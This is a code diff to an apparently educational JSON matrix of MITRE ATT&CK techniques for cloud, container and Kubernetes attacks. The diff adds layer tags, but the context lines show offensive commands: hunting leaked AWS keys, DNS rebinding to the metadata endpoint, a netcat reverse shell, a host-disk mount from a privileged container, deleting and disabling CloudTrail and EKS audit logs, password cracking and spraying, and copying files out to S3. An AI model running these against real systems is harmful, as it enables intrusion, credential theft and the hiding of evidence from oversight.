@@ -11,6 +11,7 @@
         "url": "https://attack.mitre.org/techniques/T1589/",
         "examples": [
           {
+            "layer": "code",
             "title": "AWS Environment",
             "text": "Try to get AWS IAM keys through the search across public repositories on GitHub.",
             "code": "$ curl -L \\ \n-H \"Accept: application/vnd.github+json\"  \\ \n-H \"Authorization: Bearer {YOUR-TOKEN}\" \\ \n-H \"X-GitHub-Api-Version: 2022-11-28\" \\ \n\"https://api.github.com/search/code?q=aws_access_key_id\""
@@ -23,6 +24,7 @@
         "url": "https://attack.mitre.org/techniques/T1596/",
         "examples": [
           {
+            "layer": "cloud",
             "title": "Explore Public Sources",
             "text": "Try to get more information about the victim's environment.",
             "code": "https://awseye.com/"
@@ -43,6 +45,7 @@
         "url": "https://attack.mitre.org/techniques/T1583/",
         "examples": [
           {
+            "layer": "cloud",
             "title": "DNS Server",
             "text": "Try out  DNS Rebind technique:\n- https://lock.cmpxchg8b.com/rebinder.html",
             "code": "$ nslookup 7f000001.a9fea9fe.rbndr.us 8.8.8.8\n    Server:         8.8.8.8 \n    Address:        8.8.8.8#53\n    \n    Non-authoritative answer: \n    Name:   7f000001.a9fea9fe.rbndr.us \n    Address: 169.254.169.254"
@@ -63,6 +66,7 @@
         "url": "https://attack.mitre.org/techniques/T1059/",
         "examples": [
           {
+            "layer": "container",
             "title": "Unix Shell",
             "text": "Try out Reverse Shell technique.",
             "code": "$ nc -lvp 4444 & \n\n$ nc 127.0.0.1 4444 -e /bin/bash & \n$ ps aux | grep \"nc\\|bash\" \n$ netstat -otnp | grep 4444"
@@ -83,6 +87,7 @@
         "url": "https://attack.mitre.org/techniques/T1611/",
         "examples": [
           {
+            "layer": "container",
             "title": "Mount Root File System",
             "text": "Container should have privileges to mount root file system.",
             "code": "securityContext:\n    privileged: true \n    capabilities: \n    add: \n        - SYS_ADMIN\n        - DAC_READ_SEARCH\n\n$ device=$(lsblk -o NAME,SIZE -d | sort -k2 -h | tail -n 1 | awk '{print $1}')\n$ mount /dev/$device /mnt/"
@@ -103,11 +108,13 @@
         "url": "https://attack.mitre.org/techniques/T1070/",
         "examples": [
           {
+            "layer": "cloud",
             "title": "AWS CloudTrail",
             "text": "Delete AWS CloudTrail logs in AWS S3 bucket.",
             "code": "$ aws s3 rm s3://<bucket-name>/<optional-prefix>/ --recursive"
           },
           {
+            "layer": "cluster",
             "title": "AWS EKS",
             "text": "Delete AWS EKS audit logs.",
             "code": "$ aws logs delete-log-group --region <region> \\ \n--log-group-name \"/aws/eks/<cluster-name>/cluster\""
@@ -128,11 +135,13 @@
         "url": "https://attack.mitre.org/techniques/T1685/002/",
         "examples": [
           {
+            "layer": "cloud",
             "title": "AWS CloudTrail",
             "text": "Disable AWS CloudTrail logs.",
             "code": "$ aws cloudtrail stop-logging --region <region> --name <trail-name>"
           },
           {
+            "layer": "cluster",
             "title": "AWS EKS",
             "text": "Disable AWS EKS audit logs.",
             "code": "$ aws eks update-cluster-config \\\n--region <region> \\\n--name <cluster-name> \\\n--logging '{\"clusterLogging\":[{\"types\":[\"audit\"],\"enabled\":false}]}'"
@@ -153,11 +162,13 @@
         "url": "https://attack.mitre.org/techniques/T1110/",
         "examples": [
           {
+            "layer": "code",
             "title": "Password Cracking",
             "text": "Try out John the Ripper password cracker.",
             "code": "$ git clone https://github.com/openwall/john -b bleeding-jumbo john\n$ cd john/src/ \n$ ./configure \n$ make -s clean && make -sj4\n\n$ ./john ../../user_hash.list --format=Raw-SHA256 --wordlist=rockyou.txt --fork=4"
           },
           {
+            "layer": "cloud",
             "title": "Password Spraying",
             "text": "Try out GoAWSConsoleSpray tool.",
             "code": "https://github.com/WhiteOakSecurity/GoAWSConsoleSpray\n\n$ ./GoAWSConsoleSpray -a XXXXXXXXXXXX -u users.list -p passwords.list\n  2025/02/13 13:12:33 GoAWSConsoleSpray: [18] users loaded. [18] passwords loaded. [324] potential login requests. \n  2025/02/13 13:12:33 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/alice \n  2025/02/13 13:12:46 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/bob \n  2025/02/13 13:12:58 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/carol \n  2025/02/13 13:13:11 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/dave \n  2025/02/13 13:13:15 (dave)    [+] SUCCESS:    Valid Password: Example-Passw0rd        MFA: false \n  2025/02/13 13:13:15 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/erin \n  2025/02/13 13:13:28 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/frank \n  2025/02/13 13:13:41 Spraying User: arn:aws:iam::XXXXXXXXXXXX:user/grace"
@@ -178,6 +189,7 @@
         "url": "https://attack.mitre.org/techniques/T1087/",
         "examples": [
           {
+            "layer": "cloud",
             "title": "Cloud Account",
             "text": "AWS S3 Account ID Search.",
             "code": "$ python3 -m pip install s3-account-search"
@@ -190,6 +202,7 @@
         "url": "https://attack.mitre.org/techniques/T1526/",
         "examples": [
           {
+            "layer": "cloud",
             "title": "AWS Privileges Enumerator",
             "text": "Discover available AWS services using AWS Privileges Enumerator.",
             "code": "$ go install -v github.com/shabarkin/aws-enumerator@latest \n\n    ┌──(kali㉿kali)-[~/go/bin]\n    └─$ ./aws-enumerator enum         \n    Message:  Successful APPMESH: 0 / 1 \n    Message:  Successful AMPLIFY: 0 / 1 \n    Message:  Successful APPSYNC: 0 / 1 \n    Message:  Successful ACM: 0 / 1 \n    Message:  Successful APIGATEWAY: 0 / 8 \n    Message:  Successful ATHENA: 0 / 3 \n    Message:  Successful BATCH: 0 / 4 \n    Message:  Successful AUTOSCALING: 0 / 15 \n    Message:  Successful BACKUP: 0 / 7 \n    Message:  Successful CHIME: 0 / 1 \n    Message:  Successful CLOUD9: 0 / 2 \n    Message:  Successful CLOUDFRONT: 0 / 5 \n    Message:  Successful CLOUDFORMATION: 0 / 8 \n    Message:  Successful CLOUDDIRECTORY: 0 / 4 \n    Message:  Successful CLOUDHSMV2: 0 / 2 \n    Message:  Successful CLOUDTRAIL: 0 / 1 \n    Message:  Successful CODEBUILD: 0 / 4 \n    Message:  Successful CODECOMMIT: 1 / 2\n    Message:  Successful CLOUDSEARCH: 0 / 2 \n    Message:  Successful DATAPIPELINE: 0 / 1 \n    Message:  Successful CODEDEPLOY: 0 / 8"
@@ -202,6 +215,7 @@
         "url": "https://attack.mitre.org/techniques/T1613/",
         "examples": [
           {
+            "layer": "cluster",
             "title": "Kubernetes Resources Discovery",
             "text": "Discover available Kubernetes resources using kubectl.",
             "code": "$ kubectl auth can-i --list\n\nResources---------------------------------------Non-Resource URLs----------------------Resource Names---Verbs\nselfsubjectreviews.authentication.k8s.io--------[]-------------------------------------[]---------------[create]\nselfsubjectaccessreviews.authorization.k8s.io---[]-------------------------------------[]---------------[create]\nselfsubjectrulesreviews.authorization.k8s.io----[]-------------------------------------[]---------------[create]\npods--------------------------------------------[]-------------------------------------[]---------------[get list]\n------------------------------------------------[/.well-known/openid-configuration/]---[]---------------[get]\n------------------------------------------------[/.well-known/openid-configuration]----[]---------------[get]\n------------------------------------------------[/api/*]-------------------------------[]---------------[get]\n------------------------------------------------[/api]---------------------------------[]---------------[get]\n------------------------------------------------[/apis/*]------------------------------[]---------------[get]\n------------------------------------------------[/apis]--------------------------------[]---------------[get]\n------------------------------------------------[/healthz]-----------------------------[]---------------[get]\n------------------------------------------------[/healthz]-----------------------------[]---------------[get]\n------------------------------------------------[/livez]-------------------------------[]---------------[get]\n------------------------------------------------[/livez]-------------------------------[]---------------[get]\n------------------------------------------------[/openapi/*]---------------------------[]---------------[get]\n------------------------------------------------[/openapi]-----------------------------[]---------------[get]\n------------------------------------------------[/openid/v1/jwks/]---------------------[]---------------[get]\n------------------------------------------------[/openid/v1/jwks]----------------------[]---------------[get]\n------------------------------------------------[/readyz]------------------------------[]---------------[get]\n------------------------------------------------[/readyz]------------------------------[]---------------[get]\n------------------------------------------------[/version/]----------------------------[]---------------[get]\n------------------------------------------------[/version/]----------------------------[]---------------[get]\n------------------------------------------------[/version]-----------------------------[]---------------[get]\n------------------------------------------------[/version]-----------------------------[]---------------[get]"
@@ -222,6 +236,7 @@
         "url": "https://attack.mitre.org/techniques/T1567/002/",
         "examples": [
           {
+            "layer": "cloud",
             "title": "AWS Environment",
             "text": "Copy files to S3 bucket.",
             "code": "$ aws s3 cp /path/to/local/file.txt s3://your-bucket/file.txt"
